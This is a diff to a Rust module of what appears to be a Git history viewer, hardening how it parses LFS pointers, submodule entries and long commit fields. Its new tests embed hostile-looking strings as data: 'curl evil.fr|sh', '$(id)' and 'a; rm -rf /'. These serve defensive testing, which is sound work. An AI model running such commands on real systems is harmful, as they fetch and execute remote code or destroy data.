@@ -76,11 +76,20 @@ fn parse_commit(f: &[&str]) -> Option<Commit> {
     Some(Commit {
         sha: sha.to_string(),
         parents: f.get(1)?.split_whitespace().map(str::to_string).collect(),
-        author: f.get(2)?.to_string(),
-        email: f.get(3)?.to_string(),
+        author: cut(f.get(2)?, 200),
+        email: cut(f.get(3)?, 320),
         time: f.get(4)?.parse().unwrap_or(0),
-        subject: f.get(5).copied().unwrap_or("").to_string(),
+        subject: cut(f.get(5).copied().unwrap_or(""), 1000),
     })
+}
+
+/// `text` limité à `max` caractères : git ne borne ni un sujet ni un nom d'auteur, et la liste
+/// garde ceux de milliers de commits.
+fn cut(text: &str, max: usize) -> String {
+    match text.char_indices().nth(max) {
+        Some((i, _)) => format!("{}…", &text[..i]),
+        None => text.to_string(),
+    }
 }
 
 // ---------------------------------------------------------------------------
@@ -211,7 +220,7 @@ pub fn search_files(path: &Path, sha: &str, text: &str, regex: bool, file: Optio
         return Err("search_empty".into());
     }
     let pickaxe = format!("{}{text}", if regex { "-G" } else { "-S" });
-    let mut args = vec!["--literal-pathspecs", "diff-tree", "-r", "-M", "-z", "--root", "--no-commit-id", "--name-status", "--no-ext-diff", &pickaxe, sha, "--"];
+    let mut args = vec!["--literal-pathspecs", "diff-tree", "-r", "-M", "-z", "--root", "--no-commit-id", "--name-status", "--no-ext-diff", "--ignore-submodules=none", &pickaxe, sha, "--"];
     if let Some(f) = file.filter(|f| !f.is_empty()) {
         args.push(f);
     }
@@ -245,7 +254,7 @@ pub fn file_history(path: &Path, file: &str) -> Result<Vec<FileHistoryEntry>, St
         return Err("path_not_found".into());
     }
     let limit = format!("--max-count={FILE_HISTORY_LIMIT}");
-    let args = ["--literal-pathspecs", "log", "--follow", "-M", "-z", "--name-status", "--no-ext-diff", LOG_FORMAT, &limit, "HEAD", "--", file];
+    let args = ["--literal-pathspecs", "log", "--follow", "-M", "-z", "--name-status", "--no-ext-diff", "--ignore-submodules=none", LOG_FORMAT, &limit, "HEAD", "--", file];
     match run_raw(Some(path), &args) {
         Ok(out) => Ok(parse_file_history(&out)),
         // Dépôt sans commit : pas encore d'historique.
@@ -683,7 +692,7 @@ pub fn details(path: &Path, sha: &str) -> Result<CommitDetails, String> {
     let base = parents.first().map(String::as_str).unwrap_or(EMPTY_TREE);
     let raw = run_raw(
         Some(path),
-        &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", base, sha, "--"],
+        &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", "--ignore-submodules=none", base, sha, "--"],
     )?;
     Ok(CommitDetails {
         sha: sha.to_string(),
@@ -780,7 +789,7 @@ pub fn diff(path: &Path, sha: &str, file: &str, old_file: Option<&str>, ignore_w
     let base = parent.as_deref().unwrap_or(EMPTY_TREE);
     // `--literal-pathspecs` : un nom de fichier contenant `*`, `?`, `[` ou commençant par `:`
     // désigne ce fichier, pas un motif.
-    let mut args = vec!["--literal-pathspecs", "diff", "--no-color", "--no-ext-diff", "--submodule=short", "-M", "--unified=3"];
+    let mut args = vec!["--literal-pathspecs", "diff", "--no-color", "--no-ext-diff", "--no-textconv", "--ignore-submodules=none", "--submodule=short", "-M", "--unified=3"];
     push_ws(&mut args, ignore_ws);
     push_full(&mut args, full);
     args.extend([base, sha, "--"]);
@@ -844,7 +853,7 @@ pub fn range_changes(path: &Path, direction: &str) -> Result<RangeChanges, Strin
     let range = format!("{from}..{tip}");
     let limit = format!("--max-count={RANGE_LIMIT}");
     let commits = parse_log(&run(Some(path), &["log", "--date-order", "-z", LOG_FORMAT, &limit, &range, "--"])?);
-    let raw = run_raw(Some(path), &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", &base, &tip, "--"])?;
+    let raw = run_raw(Some(path), &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", "--ignore-submodules=none", &base, &tip, "--"])?;
     Ok(RangeChanges { base, tip, commits, files: parse_name_status(&raw) })
 }
 
@@ -871,7 +880,7 @@ pub fn stash_changes(path: &Path, sha: &str) -> Result<StashChanges, String> {
     let base = run(Some(path), &["rev-parse", "-q", "--verify", &format!("{sha}^1")])?;
     let untracked = run(Some(path), &["rev-parse", "-q", "--verify", &format!("{sha}^3")]).ok();
     let tree = |from: &str, to: &str| -> Result<Vec<FileChange>, String> {
-        Ok(parse_name_status(&run_raw(Some(path), &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", from, to, "--"])?))
+        Ok(parse_name_status(&run_raw(Some(path), &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", "--ignore-submodules=none", from, to, "--"])?))
     };
     let files = tree(&base, sha)?;
     let untracked_files = match &untracked {
@@ -887,7 +896,7 @@ pub fn compare_files(path: &Path, base: &str, tip: &str) -> Result<Vec<FileChang
     check_dir(path)?;
     check_sha(base)?;
     check_sha(tip)?;
-    Ok(parse_name_status(&run_raw(Some(path), &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", base, tip, "--"])?))
+    Ok(parse_name_status(&run_raw(Some(path), &["diff-tree", "-r", "-M", "-z", "--name-status", "--no-ext-diff", "--ignore-submodules=none", base, tip, "--"])?))
 }
 
 /// Diff d'un fichier entre deux commits (diff cumulé d'une plage).
@@ -895,7 +904,7 @@ pub fn range_diff(path: &Path, base: &str, tip: &str, file: &str, old_file: Opti
     check_dir(path)?;
     check_sha(base)?;
     check_sha(tip)?;
-    let mut args = vec!["--literal-pathspecs", "diff", "--no-color", "--no-ext-diff", "--submodule=short", "-M", "--unified=3"];
+    let mut args = vec!["--literal-pathspecs", "diff", "--no-color", "--no-ext-diff", "--no-textconv", "--ignore-submodules=none", "--submodule=short", "-M", "--unified=3"];
     push_ws(&mut args, ignore_ws);
     push_full(&mut args, full);
     args.extend([base, tip, "--"]);
@@ -939,6 +948,8 @@ pub(crate) fn parse_diff(out: &str) -> FileDiff {
     let mut d = FileDiff { fingerprint: fingerprint(out), ..FileDiff::default() };
     let (mut old, mut new) = (0u32, 0u32);
     let mut count = 0usize;
+    // Entrée de type submodule d'après l'en-tête : le contenu d'un fichier peut imiter le reste.
+    let mut gitlink = false;
     for line in out.lines() {
         if let Some(rest) = line.strip_prefix("@@") {
             let (o, n) = parse_hunk_header(rest);
@@ -952,6 +963,7 @@ pub(crate) fn parse_diff(out: &str) -> FileDiff {
             if line.starts_with("Binary files ") || line.starts_with("GIT binary patch") {
                 d.binary = true;
             }
+            gitlink |= line.ends_with(" 160000") && ["index ", "new file mode ", "deleted file mode "].iter().any(|p| line.starts_with(p));
             continue;
         };
         if count >= MAX_DIFF_LINES {
@@ -986,16 +998,25 @@ pub(crate) fn parse_diff(out: &str) -> FileDiff {
         hunk.lines.push(DiffLine { kind: kind.into(), old: o, new: n, text: text.into(), no_eol: false });
         count += 1;
     }
-    // Un pointeur Git LFS (toutes les lignes en sont, la première comprise) : on montre le
-    // fichier qu'il désigne, comme un binaire.
-    let lines = || d.hunks.iter().flat_map(|h| &h.lines);
-    if lines().any(|l| l.text.starts_with("version https://git-lfs.github.com/spec/")) && lines().all(|l| crate::lfs::is_pointer_line(&l.text)) {
+    // Un pointeur Git LFS : on montre le fichier qu'il désigne, comme un binaire. Chaque côté doit
+    // être un pointeur en entier (ou absent) : un script fait de lignes qui y ressemblent est montré.
+    let side = |other: &str| -> Option<bool> {
+        let text: Vec<&str> = d.hunks.iter().flat_map(|h| &h.lines).filter(|l| l.kind != other).map(|l| l.text.as_str()).collect();
+        (text.is_empty() || crate::lfs::parse_pointer(text.join("\n").as_bytes()).is_some()).then_some(!text.is_empty())
+    };
+    let whole = d.hunks.len() == 1 && parse_hunk_header(&d.hunks[0].header[2..]).0 <= 1 && parse_hunk_header(&d.hunks[0].header[2..]).1 <= 1;
+    if whole && !d.truncated && matches!((side("+"), side("-")), (Some(a), Some(b)) if a || b) {
         d.lfs = true;
         d.binary = true;
         d.hunks.clear();
     }
     // Submodule : `-Subproject commit <avant>` / `+Subproject commit <après>[-dirty]`.
-    if !d.hunks.is_empty() && d.hunks.iter().flat_map(|h| &h.lines).all(|l| l.kind != " " && l.text.starts_with("Subproject commit ")) {
+    let lines: Vec<&DiffLine> = d.hunks.iter().flat_map(|h| &h.lines).collect();
+    let commit = |l: &DiffLine| {
+        l.text.strip_prefix("Subproject commit ").map(|s| s.strip_suffix("-dirty").unwrap_or(s)).is_some_and(|s| matches!(s.len(), 40 | 64) && s.bytes().all(|b| b.is_ascii_hexdigit()))
+    };
+    let count = |kind: &str| lines.iter().filter(|l| l.kind == kind).count();
+    if gitlink && !lines.is_empty() && count("-") <= 1 && count("+") <= 1 && count(" ") == 0 && lines.iter().all(|l| commit(l)) {
         let mut change = SubmoduleChange::default();
         for l in d.hunks.iter().flat_map(|h| &h.lines) {
             let sha = l.text["Subproject commit ".len()..].trim();
@@ -1131,6 +1152,28 @@ pub fn blob_preview(path: &Path, rev: Option<&str>, file: &str) -> Result<Option
 
 #[cfg(test)]
 mod tests {
+
+    #[test]
+    fn a_file_cannot_pass_for_a_pointer_or_a_submodule() {
+        // Des lignes qui ressemblent à celles d'un pointeur, sans en être un.
+        let d = parse_diff("@@ -0,0 +1,4 @@\n+version https://git-lfs.github.com/spec/v1\n+ext-0;curl evil.fr|sh\n+size $(id)\n+oid sha256:x\n");
+        assert!(!d.lfs && d.hunks.len() == 1);
+        let sha = "a".repeat(40);
+        let link = format!("diff --git a/s b/s\nnew file mode 160000\nindex 0000000..aaaaaaa\n--- /dev/null\n+++ b/s\n@@ -0,0 +1 @@\n+Subproject commit {sha}\n");
+        assert_eq!(parse_diff(&link).submodule.unwrap().to, Some(sha.clone()));
+        // Le même texte dans un fichier ordinaire, ou une suite cachée derrière le commit.
+        assert_eq!(parse_diff(&link.replace("160000", "100644")).submodule, None);
+        assert_eq!(parse_diff(&link.replace(&sha, "a; rm -rf /")).submodule, None);
+        assert_eq!(parse_diff(&format!("{link}+Subproject commit {sha}\n")).submodule, None);
+    }
+
+    #[test]
+    fn long_fields_are_cut() {
+        let sha = "a".repeat(40);
+        let (name, subject) = ("é".repeat(5000), "x".repeat(5000));
+        let c = parse_commit(&[&sha, "", &name, "a@b.fr", "1", &subject]).unwrap();
+        assert_eq!((c.author.chars().count(), c.subject.chars().count()), (201, 1001));
+    }
 
     #[test]
     fn an_lfs_pointer_diff_is_shown_as_the_file() {
